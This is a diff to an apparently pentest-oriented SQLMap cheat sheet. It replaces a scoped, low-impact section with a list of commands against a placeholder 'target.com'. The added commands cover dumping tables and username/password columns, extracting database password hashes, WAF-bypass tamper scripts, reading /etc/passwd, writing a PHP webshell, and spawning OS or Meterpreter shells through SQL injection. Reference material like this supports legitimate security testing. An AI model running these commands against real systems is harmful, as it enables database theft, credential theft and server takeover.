@@ -37,87 +37,47 @@ SQLMap automates SQL injection detection and database interaction. Its results d
 
 <details open>
 
-<summary>Request Setup</summary>
+<summary>Basic Enumeration</summary>
 
-{% code title="Inspect advanced options" overflow="wrap" %}
-```bash
-sqlmap -hh
+{% code title="List all databases" overflow="wrap" %}
+```text
+sqlmap -u "http://target.com/page?id=1" --dbs
 ```
 {% endcode %}
 
-{% code title="Target one query parameter" overflow="wrap" %}
-```bash
-sqlmap -u 'https://app.example.test/catalog?item=17' -p item --batch
+{% code title="List tables in a specific database" overflow="wrap" %}
+```text
+sqlmap -u "http://target.com/page?id=1" -D dbname --tables
 ```
 {% endcode %}
 
-Export the raw request from Burp and retain its method, headers, and body.
-
-{% code title="Use a captured HTTP request" overflow="wrap" %}
-```bash
-sqlmap -r requests/catalog.txt -p item --batch
+{% code title="List columns in a table" overflow="wrap" %}
+```text
+sqlmap -u "http://target.com/page?id=1" -D dbname -T tablename --columns
 ```
 {% endcode %}
 
-{% code title="Test a POST parameter" overflow="wrap" %}
-```bash
-sqlmap -u 'https://app.example.test/search' --data='term=notebook&sort=name' -p term
+{% code title="Dump entire table" overflow="wrap" %}
+```text
+sqlmap -u "http://target.com/page?id=1" -D dbname -T tablename --dump
 ```
 {% endcode %}
 
-{% code title="Mark a JSON insertion point" overflow="wrap" %}
-```bash
-sqlmap -u 'https://api.example.test/search' --data='{"query":"notebook*"}' -H 'Content-Type: application/json'
+{% code title="Dump specific columns" overflow="wrap" %}
+```text
+sqlmap -u "http://target.com/page?id=1" -D dbname -T users -C username,password --dump
 ```
 {% endcode %}
 
-{% code title="Replay through Burp" overflow="wrap" %}
-```bash
-sqlmap -r requests/catalog.txt --proxy='http://127.0.0.1:8080'
+{% code title="Get current database and user" overflow="wrap" %}
+```text
+sqlmap -u "http://target.com/page?id=1" --current-db --current-user
 ```
 {% endcode %}
 
-</details>
-
-<details open>
-
-<summary>Detection and Response Comparison</summary>
-
-Technique values are letter codes: B, E, U, S, T, and Q; UNION is U.
-
-{% code title="Restrict to boolean and UNION techniques" overflow="wrap" %}
-```bash
-sqlmap -r requests/catalog.txt -p item --technique=BU
-```
-{% endcode %}
-
-{% code title="Match a stable true-response marker" overflow="wrap" %}
-```bash
-sqlmap -r requests/catalog.txt -p item --technique=B --string='Item available'
-```
-{% endcode %}
-
-{% code title="Use text-only response comparison" overflow="wrap" %}
-```bash
-sqlmap -r requests/catalog.txt -p item --text-only
-```
-{% endcode %}
-
-{% code title="Set a known database engine" overflow="wrap" %}
-```bash
-sqlmap -r requests/catalog.txt --dbms=PostgreSQL
-```
-{% endcode %}
-
-{% code title="Refresh an anti-CSRF field" overflow="wrap" %}
-```bash
-sqlmap -r requests/catalog.txt --csrf-token=csrf --csrf-url='https://app.example.test/search'
-```
-{% endcode %}
-
-{% code title="Throttle and log requests" overflow="wrap" %}
-```bash
-sqlmap -r requests/catalog.txt --delay=0.5 --timeout=20 -t evidence/sqlmap-http.txt
+{% code title="Extract database user hashes" overflow="wrap" %}
+```text
+sqlmap -u "http://target.com/page?id=1" --passwords
 ```
 {% endcode %}
 
@@ -125,41 +85,203 @@ sqlmap -r requests/catalog.txt --delay=0.5 --timeout=20 -t evidence/sqlmap-http.
 
 <details open>
 
-<summary>Database Inspection</summary>
+<summary>Request Options</summary>
 
-{% code title="Identify database context" overflow="wrap" %}
-```bash
-sqlmap -r requests/catalog.txt --banner --current-user --current-db
+{% code title="POST request with specific parameter" overflow="wrap" %}
+```text
+sqlmap -u "http://target.com/login" --data="user=admin&pass=test" -p user
 ```
 {% endcode %}
 
-{% code title="Enumerate application tables" overflow="wrap" %}
-```bash
-sqlmap -r requests/catalog.txt -D inventory --tables
+{% code title="Use saved Burp Suite request file" overflow="wrap" %}
+```text
+sqlmap -r request.txt
 ```
 {% endcode %}
 
-{% code title="Inspect a selected table" overflow="wrap" %}
-```bash
-sqlmap -r requests/catalog.txt -D inventory -T products --columns
+{% code title="Include authentication cookie" overflow="wrap" %}
+```text
+sqlmap -u "http://target.com/page?id=1" --cookie="PHPSESSID=abc123"
 ```
 {% endcode %}
 
-{% code title="Retrieve a bounded sample" overflow="wrap" %}
-```bash
-sqlmap -r requests/catalog.txt -D inventory -T products -C id,name --dump --start=1 --stop=5
+{% code title="Add custom header" overflow="wrap" %}
+```text
+sqlmap -u "http://target.com/page?id=1" -H "Authorization: Bearer eyJ..."
 ```
 {% endcode %}
 
-{% code title="Run a read-only SQL query" overflow="wrap" %}
-```bash
-sqlmap -r requests/catalog.txt --sql-query='SELECT CURRENT_TIMESTAMP'
+{% code title="Specify injection point with * marker" overflow="wrap" %}
+```text
+sqlmap -u "http://target.com/page?id=1*"
 ```
 {% endcode %}
 
-{% code title="Keep output in one directory" overflow="wrap" %}
-```bash
-sqlmap -r requests/catalog.txt --output-dir=./evidence/sqlmap --batch
+{% code title="Route through Burp Suite proxy" overflow="wrap" %}
+```text
+sqlmap -u "http://target.com/page?id=1" --proxy="http://127.0.0.1:8080"
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Technique &amp; Detection</summary>
+
+{% code title="Maximum detection (level 1-5, risk 1-3) — more payloads, more aggressive" overflow="wrap" %}
+```text
+sqlmap -u "http://target.com/page?id=1" --level=5 --risk=3
+```
+{% endcode %}
+
+{% code title="Only UNION-based injection" overflow="wrap" %}
+```text
+sqlmap -u "http://target.com/page?id=1" --technique=UNION
+```
+{% endcode %}
+
+{% code title="Only Boolean-based blind injection" overflow="wrap" %}
+```text
+sqlmap -u "http://target.com/page?id=1" --technique=B
+```
+{% endcode %}
+
+{% code title="Only Time-based blind injection" overflow="wrap" %}
+```text
+sqlmap -u "http://target.com/page?id=1" --technique=T
+```
+{% endcode %}
+
+{% code title="Specify target DBMS (mysql/mssql/oracle/postgresql/sqlite)" overflow="wrap" %}
+```text
+sqlmap -u "http://target.com/page?id=1" --dbms=mysql
+```
+{% endcode %}
+
+{% code title="String to identify true condition in blind injection" overflow="wrap" %}
+```text
+sqlmap -u "http://target.com/page?id=1" --string="Welcome"
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>WAF Bypass (Tamper Scripts)</summary>
+
+{% code title="Replace spaces with /**/ comments" overflow="wrap" %}
+```text
+sqlmap -u "URL" --tamper=space2comment
+```
+{% endcode %}
+
+{% code title="Randomize keyword casing (SeLeCt, uNiOn)" overflow="wrap" %}
+```text
+sqlmap -u "URL" --tamper=randomcase
+```
+{% endcode %}
+
+{% code title="Replace &gt; with NOT BETWEEN 0 AND — WAF bypass" overflow="wrap" %}
+```text
+sqlmap -u "URL" --tamper=between
+```
+{% endcode %}
+
+{% code title="URL encode all characters" overflow="wrap" %}
+```text
+sqlmap -u "URL" --tamper=charencode
+```
+{% endcode %}
+
+{% code title="Replace spaces with dash comment (-- )" overflow="wrap" %}
+```text
+sqlmap -u "URL" --tamper=space2dash
+```
+{% endcode %}
+
+{% code title="Chain multiple tamper scripts" overflow="wrap" %}
+```text
+sqlmap -u "URL" --tamper=space2comment,randomcase,between
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>File &amp; OS Access</summary>
+
+{% code title="Read file from server (requires FILE privilege)" overflow="wrap" %}
+```text
+sqlmap -u "URL" --file-read="/etc/passwd"
+```
+{% endcode %}
+
+{% code title="Write webshell to server" overflow="wrap" %}
+```text
+sqlmap -u "URL" --file-write=shell.php --file-dest=/var/www/html/shell.php
+```
+{% endcode %}
+
+{% code title="Interactive OS shell via SQL injection" overflow="wrap" %}
+```text
+sqlmap -u "URL" --os-shell
+```
+{% endcode %}
+
+{% code title="Execute single OS command" overflow="wrap" %}
+```text
+sqlmap -u "URL" --os-cmd="id"
+```
+{% endcode %}
+
+{% code title="Meterpreter/VNC shell via SQL injection" overflow="wrap" %}
+```text
+sqlmap -u "URL" --os-pwn
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Automation &amp; Output</summary>
+
+{% code title="Non-interactive mode — use defaults for all prompts" overflow="wrap" %}
+```text
+sqlmap -u "URL" --batch
+```
+{% endcode %}
+
+{% code title="Dump all non-system databases" overflow="wrap" %}
+```text
+sqlmap -u "URL" --dump-all --exclude-sysdbs
+```
+{% endcode %}
+
+{% code title="Use 10 threads for faster enumeration" overflow="wrap" %}
+```text
+sqlmap -u "URL" --threads=10
+```
+{% endcode %}
+
+{% code title="Automatically detect and test HTML forms" overflow="wrap" %}
+```text
+sqlmap -u "URL" --forms
+```
+{% endcode %}
+
+{% code title="Crawl 3 levels deep and test all found parameters" overflow="wrap" %}
+```text
+sqlmap -u "URL" --crawl=3
+```
+{% endcode %}
+
+{% code title="Save results to specific directory" overflow="wrap" %}
+```text
+sqlmap -u "URL" --output-dir=/tmp/sqlmap_results
 ```
 {% endcode %}
 
